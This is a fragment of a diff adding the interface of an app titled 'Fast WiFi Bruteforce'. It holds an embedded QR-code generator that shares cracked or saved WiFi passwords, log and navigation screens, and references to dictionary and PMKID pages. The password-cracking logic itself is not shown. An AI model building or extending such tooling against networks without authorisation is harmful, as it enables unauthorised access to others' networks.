+                    for (var i = 0; i < 18; i += 1) {
+                        var mod = (!test && ((bits >> i) & 1) == 1);
+                        _modules[i % 3 + _moduleCount - 8 - 3][Math.floor(i / 3)] = mod;
+                    }
+                };
+                var setupTypeInfo = function (test, maskPattern) {
+                    var data = (_errorCorrectionLevel << 3) | maskPattern;
+                    var bits = QRUtil.getBCHTypeInfo(data);
+                    for (var i = 0; i < 15; i += 1) {
+                        var mod = (!test && ((bits >> i) & 1) == 1);
+                        if (i < 6) _modules[i][8] = mod;
+                        else if (i < 8) _modules[i + 1][8] = mod;
+                        else _modules[_moduleCount - 15 + i][8] = mod;
+                    }
+                    for (var i = 0; i < 15; i += 1) {
+                        var mod = (!test && ((bits >> i) & 1) == 1);
+                        if (i < 8) _modules[8][_moduleCount - i - 1] = mod;
+                        else if (i < 9) _modules[8][15 - i - 1 + 1] = mod;
+                        else _modules[8][15 - i - 1] = mod;
+                    }
+                    _modules[_moduleCount - 8][8] = (!test);
+                };
+                var mapData = function (data, maskPattern) {
+                    var inc = -1, row = _moduleCount - 1, bitIndex = 7, byteIndex = 0;
+                    var maskFunc = QRUtil.getMaskFunction(maskPattern);
+                    for (var col = _moduleCount - 1; col > 0; col -= 2) {
+                        if (col == 6) col -= 1;
+                        while (true) {
+                            for (var c = 0; c < 2; c += 1) {
+                                if (_modules[row][col - c] == null) {
+                                    var dark = false;
+                                    if (byteIndex < data.length) dark = (((data[byteIndex] >>> bitIndex) & 1) == 1);
+                                    var mask = maskFunc(row, col - c);
+                                    if (mask) dark = !dark;
+                                    _modules[row][col - c] = dark;
+                                    bitIndex -= 1;
+                                    if (bitIndex == -1) { byteIndex += 1; bitIndex = 7; }
+                                }
+                            }
+                            row += inc;
+                            if (row < 0 || _moduleCount <= row) { row -= inc; inc = -inc; break; }
+                        }
+                    }
+                };
+                var createData = function (typeNumber, errorCorrectionLevel, dataList) {
+                    var rsBlocks = QRRSBlock.getRSBlocks(typeNumber, errorCorrectionLevel);
+                    var buffer = new QRBitBuffer();
+                    for (var i = 0; i < dataList.length; i += 1) {
+                        var data = dataList[i];
+                        buffer.put(data.getMode(), 4);
+                        buffer.put(data.getLength(), QRUtil.getLengthInBits(data.getMode(), typeNumber));
+                        data.write(buffer);
+                    }
+                    var totalDataCount = 0;
+                    for (var i = 0; i < rsBlocks.length; i += 1) totalDataCount += rsBlocks[i].dataCount;
+                    if (buffer.getLengthInBits() > totalDataCount * 8) throw new Error('code length overflow.');
+                    if (buffer.getLengthInBits() + 4 <= totalDataCount * 8) buffer.put(0, 4);
+                    while (buffer.getLengthInBits() % 8 != 0) buffer.putBit(false);
+                    while (true) {
+                        if (buffer.getLengthInBits() >= totalDataCount * 8) break;
+                        buffer.put(PAD0, 8);
+                        if (buffer.getLengthInBits() >= totalDataCount * 8) break;
+                        buffer.put(PAD1, 8);
+                    }
+                    return createBytes(buffer, rsBlocks);
+                };
+                var createBytes = function (buffer, rsBlocks) {
+                    var offset = 0, maxDcCount = 0, maxEcCount = 0;
+                    var dcdata = new Array(rsBlocks.length);
+                    var ecdata = new Array(rsBlocks.length);
+                    for (var r = 0; r < rsBlocks.length; r += 1) {
+                        var dcCount = rsBlocks[r].dataCount;
+                        var ecCount = rsBlocks[r].totalCount - dcCount;
+                        maxDcCount = Math.max(maxDcCount, dcCount);
+                        maxEcCount = Math.max(maxEcCount, ecCount);
+                        dcdata[r] = new Array(dcCount);
+                        for (var i = 0; i < dcdata[r].length; i += 1) dcdata[r][i] = 0xff & buffer.buffer[i + offset];
+                        offset += dcCount;
+                        var rsPoly = QRUtil.getErrorCorrectPolynomial(ecCount);
+                        var rawPoly = new QRPolynomial(dcdata[r], rsPoly.getLength() - 1);
+                        var modPoly = rawPoly.mod(rsPoly);
+                        ecdata[r] = new Array(rsPoly.getLength() - 1);
+                        for (var i = 0; i < ecdata[r].length; i += 1) {
+                            var modIndex = i + modPoly.getLength() - ecdata[r].length;
+                            ecdata[r][i] = (modIndex >= 0) ? modPoly.get(modIndex) : 0;
+                        }
+                    }
+                    var totalCodeCount = 0;
+                    for (var i = 0; i < rsBlocks.length; i += 1) totalCodeCount += rsBlocks[i].totalCount;
+                    var data = new Array(totalCodeCount);
+                    var index = 0;
+                    for (var i = 0; i < maxDcCount; i += 1) {
+                        for (var r = 0; r < rsBlocks.length; r += 1) {
+                            if (i < dcdata[r].length) data[index++] = dcdata[r][i];
+                        }
+                    }
+                    for (var i = 0; i < maxEcCount; i += 1) {
+                        for (var r = 0; r < rsBlocks.length; r += 1) {
+                            if (i < ecdata[r].length) data[index++] = ecdata[r][i];
+                        }
+                    }
+                    return data;
+                };
+                var getModuleCount = function () { return _moduleCount; };
+                var isDark = function (row, col) { return _modules[row][col]; };
+                var addData = function (data) {
+                    dataList.push(QR8bitByte(data));
+                    _dataCache = null;
+                };
+                _this.addData = addData;
+                _this.getModuleCount = getModuleCount;
+                _this.isDark = isDark;
+                _this.make = function () {
+                    if (_typeNumber < 1) {
+                        var typeNumber = 1;
+                        for (; typeNumber < 40; typeNumber++) {
+                            var rsBlocks = QRRSBlock.getRSBlocks(typeNumber, _errorCorrectionLevel);
+                            var buffer = new QRBitBuffer();
+                            for (var i = 0; i < dataList.length; i++) {
+                                var data = dataList[i];
+                                buffer.put(data.getMode(), 4);
+                                buffer.put(data.getLength(), QRUtil.getLengthInBits(data.getMode(), typeNumber));
+                                data.write(buffer);
+                            }
+                            var totalDataCount = 0;
+                            for (var i = 0; i < rsBlocks.length; i++) totalDataCount += rsBlocks[i].dataCount;
+                            if (buffer.getLengthInBits() <= totalDataCount * 8) break;
+                        }
+                        _typeNumber = typeNumber;
+                    }
+                    makeImpl(false, getBestMaskPattern());
+                };
+                return _this;
+            };
+            var QRMode = { MODE_8BIT_BYTE: 4 };
+            var QRErrorCorrectionLevel = { L: 1, M: 0, Q: 3, H: 2 };
+            var QRMaskPattern = { PATTERN000: 0, PATTERN001: 1, PATTERN010: 2, PATTERN011: 3, PATTERN100: 4, PATTERN101: 5, PATTERN110: 6, PATTERN111: 7 };
+            var QRUtil = {
+                PATTERN_POSITION_TABLE: [[], [6, 18], [6, 22], [6, 26], [6, 30], [6, 34], [6, 22, 38], [6, 24, 42], [6, 26, 46], [6, 28, 50], [6, 30, 54], [6, 32, 58], [6, 34, 62], [6, 26, 46, 66], [6, 26, 48, 70], [6, 26, 50, 74], [6, 30, 54, 78], [6, 30, 56, 82], [6, 30, 58, 86], [6, 34, 62, 90], [6, 28, 50, 72, 94], [6, 26, 50, 74, 98], [6, 30, 54, 78, 102], [6, 28, 54, 80, 106], [6, 32, 58, 84, 110], [6, 30, 58, 86, 114], [6, 34, 62, 90, 118], [6, 26, 50, 74, 98, 122], [6, 30, 54, 78, 102, 126], [6, 26, 52, 78, 104, 130], [6, 30, 56, 82, 108, 134], [6, 34, 60, 86, 112, 138], [6, 30, 58, 86, 114, 142], [6, 34, 62, 90, 118, 146], [6, 30, 54, 78, 102, 126, 150], [6, 24, 50, 76, 102, 128, 154], [6, 28, 54, 80, 106, 132, 158], [6, 32, 58, 84, 110, 136, 162], [6, 26, 54, 82, 110, 138, 166], [6, 30, 58, 86, 114, 142, 170]],
+                G15: (1 << 10) | (1 << 8) | (1 << 5) | (1 << 4) | (1 << 2) | (1 << 1) | (1 << 0),
+                G18: (1 << 12) | (1 << 11) | (1 << 10) | (1 << 9) | (1 << 8) | (1 << 5) | (1 << 2) | (1 << 0),
+                G15_MASK: (1 << 14) | (1 << 12) | (1 << 10) | (1 << 4) | (1 << 1),
+                getBCHTypeInfo: function (data) {
+                    var d = data << 10;
+                    while (QRUtil.getBCHDigit(d) - QRUtil.getBCHDigit(QRUtil.G15) >= 0) d ^= (QRUtil.G15 << (QRUtil.getBCHDigit(d) - QRUtil.getBCHDigit(QRUtil.G15)));
+                    return ((data << 10) | d) ^ QRUtil.G15_MASK;
+                },
+                getBCHTypeNumber: function (data) {
+                    var d = data << 12;
+                    while (QRUtil.getBCHDigit(d) - QRUtil.getBCHDigit(QRUtil.G18) >= 0) d ^= (QRUtil.G18 << (QRUtil.getBCHDigit(d) - QRUtil.getBCHDigit(QRUtil.G18)));
+                    return (data << 12) | d;
+                },
+                getBCHDigit: function (data) {
+                    var digit = 0;
+                    while (data != 0) { digit += 1; data >>>= 1; }
+                    return digit;
+                },
+                getPatternPosition: function (typeNumber) { return QRUtil.PATTERN_POSITION_TABLE[typeNumber - 1]; },
+                getMaskFunction: function (maskPattern) {
+                    switch (maskPattern) {
+                        case QRMaskPattern.PATTERN000: return function (i, j) { return (i + j) % 2 == 0; };
+                        case QRMaskPattern.PATTERN001: return function (i, j) { return i % 2 == 0; };
+                        case QRMaskPattern.PATTERN010: return function (i, j) { return j % 3 == 0; };
+                        case QRMaskPattern.PATTERN011: return function (i, j) { return (i + j) % 3 == 0; };
+                        case QRMaskPattern.PATTERN100: return function (i, j) { return (Math.floor(i / 2) + Math.floor(j / 3)) % 2 == 0; };
+                        case QRMaskPattern.PATTERN101: return function (i, j) { return (i * j) % 2 + (i * j) % 3 == 0; };
+                        case QRMaskPattern.PATTERN110: return function (i, j) { return ((i * j) % 2 + (i * j) % 3) % 2 == 0; };
+                        case QRMaskPattern.PATTERN111: return function (i, j) { return ((i * j) % 3 + (i + j) % 2) % 2 == 0; };
+                        default: throw new Error('bad maskPattern:' + maskPattern);
+                    }
+                },
+                getErrorCorrectPolynomial: function (errorCorrectLength) {
+                    var a = new QRPolynomial([1], 0);
+                    for (var i = 0; i < errorCorrectLength; i += 1) a = a.multiply(new QRPolynomial([1, QRMath.gexp(i)], 0));
+                    return a;
+                },
+                getLengthInBits: function (mode, type) {
+                    if (1 <= type && type < 10) {
+                        switch (mode) { case QRMode.MODE_8BIT_BYTE: return 8; }
+                    } else if (type < 27) {
+                        switch (mode) { case QRMode.MODE_8BIT_BYTE: return 16; }
+                    } else if (type < 41) {
+                        switch (mode) { case QRMode.MODE_8BIT_BYTE: return 16; }
+                    }
+                    throw new Error('mode:' + mode + ', type:' + type);
+                },
+                getLostPoint: function (qrCode) {
+                    var moduleCount = qrCode.getModuleCount();
+                    var lostPoint = 0;
+                    for (var row = 0; row < moduleCount; row += 1) {
+                        for (var col = 0; col < moduleCount; col += 1) {
+                            var sameCount = 0;
+                            var dark = qrCode.isDark(row, col);
+                            for (var r = -1; r <= 1; r += 1) {
+                                if (row + r < 0 || moduleCount <= row + r) continue;
+                                for (var c = -1; c <= 1; c += 1) {
+                                    if (col + c < 0 || moduleCount <= col + c) continue;
+                                    if (r == 0 && c == 0) continue;
+                                    if (dark == qrCode.isDark(row + r, col + c)) sameCount += 1;
+                                }
+                            }
+                            if (sameCount > 5) lostPoint += (3 + sameCount - 5);
+                        }
+                    }
+                    for (var row = 0; row < moduleCount - 1; row += 1) {
+                        for (var col = 0; col < moduleCount - 1; col += 1) {
+                            var count = 0;
+                            if (qrCode.isDark(row, col)) count += 1;
+                            if (qrCode.isDark(row + 1, col)) count += 1;
+                            if (qrCode.isDark(row, col + 1)) count += 1;
+                            if (qrCode.isDark(row + 1, col + 1)) count += 1;
+                            if (count == 0 || count == 4) lostPoint += 3;
+                        }
+                    }
+                    for (var row = 0; row < moduleCount; row += 1) {
+                        for (var col = 0; col < moduleCount - 6; col += 1) {
+                            if (qrCode.isDark(row, col) && !qrCode.isDark(row, col + 1) && qrCode.isDark(row, col + 2) && qrCode.isDark(row, col + 3) && qrCode.isDark(row, col + 4) && !qrCode.isDark(row, col + 5) && qrCode.isDark(row, col + 6)) lostPoint += 40;
+                        }
+                    }
+                    for (var col = 0; col < moduleCount; col += 1) {
+                        for (var row = 0; row < moduleCount - 6; row += 1) {
+                            if (qrCode.isDark(row, col) && !qrCode.isDark(row + 1, col) && qrCode.isDark(row + 2, col) && qrCode.isDark(row + 3, col) && qrCode.isDark(row + 4, col) && !qrCode.isDark(row + 5, col) && qrCode.isDark(row + 6, col)) lostPoint += 40;
+                        }
+                    }
+                    var darkCount = 0;
+                    for (var col = 0; col < moduleCount; col += 1) {
+                        for (var row = 0; row < moduleCount; row += 1) {
+                            if (qrCode.isDark(row, col)) darkCount += 1;
+                        }
+                    }
+                    var ratio = Math.abs(100 * darkCount / moduleCount / moduleCount - 50) / 5;
+                    lostPoint += ratio * 10;
+                    return lostPoint;
+                }
+            };
+            var QRMath = {
+                glog: function (n) { if (n < 1) throw new Error('glog(' + n + ')'); return QRMath.LOG_TABLE[n]; },
+                gexp: function (n) { while (n < 0) n += 255; while (n >= 256) n -= 255; return QRMath.EXP_TABLE[n]; },
+                EXP_TABLE: new Array(256),
+                LOG_TABLE: new Array(256)
+            };
+            for (var i = 0; i < 8; i += 1) QRMath.EXP_TABLE[i] = 1 << i;
+            for (var i = 8; i < 256; i += 1) QRMath.EXP_TABLE[i] = QRMath.EXP_TABLE[i - 4] ^ QRMath.EXP_TABLE[i - 5] ^ QRMath.EXP_TABLE[i - 6] ^ QRMath.EXP_TABLE[i - 8];
+            for (var i = 0; i < 255; i += 1) QRMath.LOG_TABLE[QRMath.EXP_TABLE[i]] = i;
+            var QRPolynomial = function (num, shift) {
+                if (num.length == undefined) throw new Error(num.length + '/' + shift);
+                var offset = 0;
+                while (offset < num.length && num[offset] == 0) offset += 1;
+                this.num = new Array(num.length - offset + shift);
+                for (var i = 0; i < num.length - offset; i += 1) this.num[i] = num[i + offset];
+            };
+            QRPolynomial.prototype = {
+                get: function (index) { return this.num[index]; },
+                getLength: function () { return this.num.length; },
+                multiply: function (e) {
+                    var num = new Array(this.getLength() + e.getLength() - 1);
+                    for (var i = 0; i < this.getLength(); i += 1) {
+                        for (var j = 0; j < e.getLength(); j += 1) {
+                            num[i + j] ^= QRMath.gexp(QRMath.glog(this.get(i)) + QRMath.glog(e.get(j)));
+                        }
+                    }
+                    return new QRPolynomial(num, 0);
+                },
+                mod: function (e) {
+                    if (this.getLength() - e.getLength() < 0) return this;
+                    var ratio = QRMath.glog(this.get(0)) - QRMath.glog(e.get(0));
+                    var num = new Array(this.getLength());
+                    for (var i = 0; i < this.getLength(); i += 1) num[i] = this.get(i);
+                    for (var i = 0; i < e.getLength(); i += 1) num[i] ^= QRMath.gexp(QRMath.glog(e.get(i)) + ratio);
+                    return new QRPolynomial(num, 0).mod(e);
+                }
+            };
+            var QRRSBlock = function (totalCount, dataCount) {
+                this.totalCount = totalCount;
+                this.dataCount = dataCount;
+            };
+            QRRSBlock.RS_BLOCK_TABLE = [
+                [1, 26, 19], [1, 26, 16], [1, 26, 13], [1, 26, 9],
+                [1, 44, 34], [1, 44, 28], [1, 44, 22], [1, 44, 16],
+                [1, 70, 55], [1, 70, 44], [2, 35, 17], [2, 35, 13],
+                [1, 100, 80], [2, 50, 32], [2, 50, 24], [4, 25, 9],
+                [1, 134, 108], [2, 67, 43], [2, 33, 15, 2, 34, 16], [2, 33, 11, 2, 34, 12],
+                [2, 86, 68], [4, 43, 27], [4, 43, 19], [4, 43, 15],
+                [2, 98, 78], [4, 49, 31], [2, 32, 14, 4, 33, 15], [4, 39, 13, 1, 40, 14],
+                [2, 121, 97], [2, 60, 38, 2, 61, 39], [4, 40, 18, 2, 41, 19], [4, 40, 14, 2, 41, 15],
+                [2, 146, 116], [3, 58, 36, 2, 59, 37], [4, 36, 16, 4, 37, 17], [4, 36, 12, 4, 37, 13],
+                [2, 86, 68, 2, 87, 69], [4, 69, 43, 1, 70, 44], [6, 43, 19, 2, 44, 20], [6, 43, 15, 2, 44, 16],
+                [4, 101, 81], [1, 80, 50, 4, 81, 51], [4, 50, 22, 4, 51, 23], [3, 36, 12, 8, 37, 13],
+                [2, 116, 92, 2, 117, 93], [6, 58, 36, 2, 59, 37], [4, 46, 20, 6, 47, 21], [7, 42, 14, 4, 43, 15],
+                [4, 133, 107], [8, 59, 37, 1, 60, 38], [8, 44, 20, 4, 45, 21], [12, 33, 11, 4, 34, 12],
+                [3, 145, 115, 1, 146, 116], [4, 64, 40, 5, 65, 41], [11, 36, 16, 5, 37, 17], [11, 36, 12, 5, 37, 13],
+                [5, 109, 87, 1, 110, 88], [5, 65, 41, 5, 66, 42], [5, 54, 24, 7, 55, 25], [11, 36, 12, 7, 37, 13],
+                [5, 122, 98, 1, 123, 99], [7, 73, 45, 3, 74, 46], [15, 43, 19, 2, 44, 20], [3, 45, 15, 13, 46, 16],
+                [1, 135, 107, 5, 136, 108], [10, 74, 46, 1, 75, 47], [1, 50, 22, 15, 51, 23], [2, 42, 14, 17, 43, 15],
+                [5, 150, 120, 1, 151, 121], [9, 69, 43, 4, 70, 44], [17, 50, 22, 1, 51, 23], [2, 42, 14, 19, 43, 15],
+                [3, 141, 113, 4, 142, 114], [3, 70, 44, 11, 71, 45], [17, 47, 21, 4, 48, 22], [9, 39, 13, 16, 40, 14],
+                [3, 135, 107, 5, 136, 108], [3, 67, 41, 13, 68, 42], [15, 54, 24, 5, 55, 25], [15, 43, 15, 10, 44, 16],
+                [4, 144, 116, 4, 145, 117], [17, 68, 42], [17, 50, 22, 6, 51, 23], [19, 46, 16, 6, 47, 17],
+                [2, 139, 111, 7, 140, 112], [17, 74, 46], [7, 54, 24, 16, 55, 25], [34, 37, 13],
+                [4, 151, 121, 5, 152, 122], [4, 75, 47, 14, 76, 48], [11, 54, 24, 14, 55, 25], [16, 45, 15, 14, 46, 16],
+                [6, 147, 117, 4, 148, 118], [6, 73, 45, 14, 74, 46], [11, 54, 24, 16, 55, 25], [30, 46, 16, 2, 47, 17],
+                [8, 132, 106, 4, 133, 107], [8, 75, 47, 13, 76, 48], [7, 54, 24, 22, 55, 25], [22, 45, 15, 13, 46, 16],
+                [10, 142, 114, 2, 143, 115], [19, 74, 46, 4, 75, 47], [28, 50, 22, 6, 51, 23], [33, 46, 16, 4, 47, 17],
+                [8, 152, 122, 4, 153, 123], [22, 73, 45, 3, 74, 46], [8, 53, 23, 26, 54, 24], [12, 45, 15, 28, 46, 16],
+                [3, 147, 117, 10, 148, 118], [3, 73, 45, 23, 74, 46], [4, 54, 24, 31, 55, 25], [11, 45, 15, 31, 46, 16],
+                [7, 146, 116, 7, 147, 117], [21, 73, 45, 7, 74, 46], [1, 53, 23, 37, 54, 24], [19, 45, 15, 26, 46, 16],
+                [5, 145, 115, 10, 146, 116], [19, 75, 47, 10, 76, 48], [15, 54, 24, 25, 55, 25], [23, 45, 15, 25, 46, 16],
+                [13, 145, 115, 3, 146, 116], [2, 74, 46, 29, 75, 47], [42, 54, 24, 1, 55, 25], [23, 45, 15, 28, 46, 16],
+                [17, 145, 115], [10, 74, 46, 23, 75, 47], [10, 54, 24, 35, 55, 25], [19, 45, 15, 35, 46, 16],
+                [17, 145, 115, 1, 146, 116], [14, 74, 46, 21, 75, 47], [29, 54, 24, 19, 55, 25], [11, 45, 15, 46, 46, 16],
+                [13, 145, 115, 6, 146, 116], [14, 74, 46, 23, 75, 47], [44, 54, 24, 7, 55, 25], [59, 46, 16, 1, 47, 17],
+                [12, 151, 121, 7, 152, 122], [12, 75, 47, 26, 76, 48], [39, 54, 24, 14, 55, 25], [22, 45, 15, 41, 46, 16],
+                [6, 151, 121, 14, 152, 122], [6, 75, 47, 34, 76, 48], [46, 54, 24, 10, 55, 25], [2, 45, 15, 64, 46, 16],
+                [17, 152, 122, 4, 153, 123], [29, 74, 46, 14, 75, 47], [49, 54, 24, 10, 55, 25], [24, 45, 15, 46, 46, 16],
+                [4, 152, 122, 18, 153, 123], [13, 74, 46, 32, 75, 47], [48, 54, 24, 14, 55, 25], [42, 45, 15, 32, 46, 16],
+                [20, 147, 117, 4, 148, 118], [40, 75, 47, 7, 76, 48], [43, 54, 24, 22, 55, 25], [10, 45, 15, 67, 46, 16],
+                [19, 148, 118, 6, 149, 119], [18, 75, 47, 31, 76, 48], [34, 54, 24, 34, 55, 25], [20, 45, 15, 61, 46, 16]
+            ];
+            QRRSBlock.getRSBlocks = function (typeNumber, errorCorrectionLevel) {
+                var rsBlock = QRRSBlock.getRsBlockTable(typeNumber, errorCorrectionLevel);
+                if (rsBlock == undefined) throw new Error('bad rs block @ typeNumber:' + typeNumber + '/errorCorrectionLevel:' + errorCorrectionLevel);
+                var length = rsBlock.length / 3;
+                var list = [];
+                for (var i = 0; i < length; i += 1) {
+                    var count = rsBlock[i * 3 + 0];
+                    var totalCount = rsBlock[i * 3 + 1];
+                    var dataCount = rsBlock[i * 3 + 2];
+                    for (var j = 0; j < count; j += 1) list.push(new QRRSBlock(totalCount, dataCount));
+                }
+                return list;
+            };
+            QRRSBlock.getRsBlockTable = function (typeNumber, errorCorrectionLevel) {
+                switch (errorCorrectionLevel) {
+                    case QRErrorCorrectionLevel.L: return QRRSBlock.RS_BLOCK_TABLE[(typeNumber - 1) * 4 + 0];
+                    case QRErrorCorrectionLevel.M: return QRRSBlock.RS_BLOCK_TABLE[(typeNumber - 1) * 4 + 1];
+                    case QRErrorCorrectionLevel.Q: return QRRSBlock.RS_BLOCK_TABLE[(typeNumber - 1) * 4 + 2];
+                    case QRErrorCorrectionLevel.H: return QRRSBlock.RS_BLOCK_TABLE[(typeNumber - 1) * 4 + 3];
+                    default: return undefined;
+                }
+            };
+            var QRBitBuffer = function () {
+                this.buffer = [];
+                this.length = 0;
+            };
+            QRBitBuffer.prototype = {
+                get: function (index) {
+                    var bufIndex = Math.floor(index / 8);
+                    return ((this.buffer[bufIndex] >>> (7 - index % 8)) & 1) == 1;
+                },
+                put: function (num, length) {
+                    for (var i = 0; i < length; i += 1) this.putBit(((num >>> (length - i - 1)) & 1) == 1);
+                },
+                getLengthInBits: function () { return this.length; },
+                putBit: function (bit) {
+                    var bufIndex = Math.floor(this.length / 8);
+                    if (this.buffer.length <= bufIndex) this.buffer.push(0);
+                    if (bit) this.buffer[bufIndex] |= (0x80 >>> (this.length % 8));
+                    this.length += 1;
+                }
+            };
+            var QR8bitByte = function (data) {
+                this.mode = QRMode.MODE_8BIT_BYTE;
+                this.data = data;
+            };
+            QR8bitByte.prototype = {
+                getMode: function () { return this.mode; },
+                getLength: function (buffer) { return this.data.length; },
+                write: function (buffer) {
+                    for (var i = 0; i < this.data.length; i += 1) buffer.put(this.data.charCodeAt(i), 8);
+                }
+            };
+            return qrcode;
+        }();
+        var qr = qrcode(0, 'M');
+        qr.addData(wifi_str);
+        qr.make();
+        var count = qr.getModuleCount();
+        var cellSize = 4;
+        var size = count * cellSize;
+        var c = document.getElementById("c");
+        c.width = size;
+        c.height = size;
+        var ctx = c.getContext("2d");
+        ctx.fillStyle = "#ffffff";
+        ctx.fillRect(0, 0, size, size);
+        ctx.fillStyle = "#000000";
+        for (var row = 0; row < count; row++) {
+            for (var col = 0; col < count; col++) {
+                if (qr.isDark(row, col)) {
+                    ctx.fillRect(col * cellSize, row * cellSize, cellSize, cellSize);
+                }
+            }
+        }
+        """
+
+        html = (
+            '<!doctype html><html><head><meta charset="utf-8">'
+            '<meta name="viewport" content="width=device-width,'
+            'initial-scale=1,user-scalable=no">'
+            '<style>'
+            'html,body{background:#14101c;color:#e8dcff;margin:0;'
+            'font-family:sans-serif;display:flex;justify-content:center;'
+            'align-items:center;height:100%;flex-direction:column;'
+            'padding:16px;box-sizing:border-box}'
+            '#qrwrap{background:#fff;padding:16px;border-radius:16px;'
+            'width:min(80vw,320px);height:min(80vw,320px);'
+            'display:flex;justify-content:center;align-items:center;'
+            'box-shadow:0 8px 32px rgba(0,0,0,0.4)}'
+            'canvas{max-width:100%;max-height:100%;display:block}'
+            '.txt{margin-top:16px;font-family:monospace;font-size:11px;'
+            'color:#a89bc4;word-break:break-all;text-align:center;'
+            'max-width:90%;background:#1e1a2a;padding:10px 12px;'
+            'border-radius:10px}'
+            '</style></head><body>'
+            '<div id="qrwrap"><canvas id="c"></canvas></div>'
+            '<div class="txt">' + esc(wifi_str) + '</div>'
+            '<script>' + qr_js + '</script>'
+            '</body></html>'
+        )
+
+        children = [
+            ui.button("←  На главную", self._bind(self._go, "main"),
+                      style="filled"),
+            ui.card([
+                ui.text("🔳  QR ПАРОЛЯ", "labelSmall", color="secondary"),
+                ui.text(ssid, "titleMedium"),
+                ui.text("Отсканируйте другим телефоном (генерация на устройстве)",
+                        "bodySmall", color="secondary"),
+            ]),
+        ]
+
+        try:
+            children.append(ui.card([
+                ui.webview(html=html, height=460, fill_max_size=False),
+            ], padding=4))
+        except Exception as exc:
+            self._log("error", "qr webview: " + str(exc)[:200])
+            children.append(ui.card([
+                ui.text("QR недоступен", "bodyMedium", color="error"),
+                ui.text(wifi_str, "bodySmall", color="muted"),
+            ]))
+
+        children.append(ui.card([
+            ui.text("💡  ФОРМАТ", "labelSmall", color="secondary"),
+            ui.text("WIFI:S:<SSID>;T:WPA;P:<пароль>;;",
+                    "bodySmall", color="secondary"),
+            ui.row([
+                self._button(ui, "📤  Поделиться", self._share_candidate,
+                             style="tonal"),
+                self._button(ui, "📋  Копировать", self._copy_wifi_string,
+                             style="tonal"),
+            ]),
+        ]))
+
+        children.append(self._bottom_nav(ui))
+        return children
+
+    def _logs_ui(self, ui):
+        with self._log_lock:
+            logs = list(self._logs)
+
+        children = [ui.card([
+            ui.text("📋  ЖУРНАЛ", "labelSmall", color="secondary"),
+            ui.text("Команды скрыты; ответы сохранены",
+                    "bodySmall", color="secondary"),
+            ui.row([
+                self._button(ui, "💾  Экспорт", self._launch,
+                             self._export_logs, enabled=not self._busy,
+                             style="filled"),
+                self._button(ui, "🗑  Очистить", self._clear_logs,
+                             style="text"),
+            ]),
+        ])]
+
+        if not logs:
+            children.append(ui.card([
+                ui.text("Пусто", "bodyMedium", color="secondary"),
+            ]))
+            children.append(self._bottom_nav(ui))
+            return children
+
+        colors = {"error": "error", "warning": "warning",
+                  "success": "success", "info": "secondary"}
+        marks = {"error": "✖", "warning": "⚠", "success": "✔", "info": "•"}
+
+        log_lines = []
+        for level, stamp, message in reversed(logs[-80:]):
+            log_lines.append(ui.text(
+                "{} {}  {}".format(marks.get(level, "•"), stamp, message),
+                "labelSmall",
+                color=colors.get(level, "secondary")))
+
+        children.append(ui.card(log_lines))
+        if len(logs) > 80:
+            children.append(ui.text(
+                "Показаны 80 последних.", "bodySmall", color="muted"))
+
+        children.append(self._bottom_nav(ui))
+        return children
+
+    def screen_main(self, ui, api, state):
+        try:
+            self.api = api
+
+            if not self._ready:
+                return ui.scaffold(
+                    title="Fast WiFi Bruteforce",
+                    content=ui.text(self._init_error or "Не готов",
+                                    "bodyMedium", color="warning"))
+
+            if (not self._shell_checked_with_api
+                    or self._shell_mode == "unknown"):
+                self._shell_checked_with_api = True
+                try:
+                    self._detect_shell_mode()
+                    self._log("info",
+                              "shell mode после api: " + self._shell_mode)
+                except Exception as exc:
+                    self._log("warning",
+                              "detect api: " + str(exc)[:150])
+
+            renderers = {
+                "main": self._main_ui,
+                "networks": self._networks_ui,
+                "dicts": self._dicts_ui,
+                "browser": self._browser_ui,
+                "search": self._search_ui,
+                "saved": self._saved_ui,
+                "graph": self._graph_ui,
+                "qr": self._qr_ui,
+                "pmkid": self._pmkid_ui,
+                "logs": self._logs_ui,
+            }
+            renderer = renderers.get(self._page, self._main_ui)
+
+            body = []
+            body.extend(self._busy_ui(ui))
+            body.extend(renderer(ui))
+
+            if self._page in ("graph", "qr"):
+                content = ui.column(body, padding=16, spacing=10,
+                                    fill_max_size=False)
+            else:
+                content = ui.lazy_column(body, padding=16, spacing=10,
+                                         fill_max_size=True)
+
+            return ui.scaffold(
+                title="Fast WiFi Bruteforce",
+                content=content)
+
+        except Exception as exc:
+            self._log("error", "UI: " + str(exc)[:240])
+            try:
+                return ui.scaffold(
+                    title="Fast WiFi Bruteforce",
+                    content=ui.column([
+                        ui.text("Ошибка UI", "titleLarge", color="error"),
+                        ui.text(str(exc)[:300], "bodySmall", color="warning"),
+                        ui.button("🏠  На главную",
+                                  self._bind(self._go, "main"),
+                                  style="tonal"),
+                    ], padding=16, spacing=10, fill_max_size=False))
+            except Exception:
+                return ui.scaffold(title="Ошибка",
+                                   content=ui.text("UI сломан"))
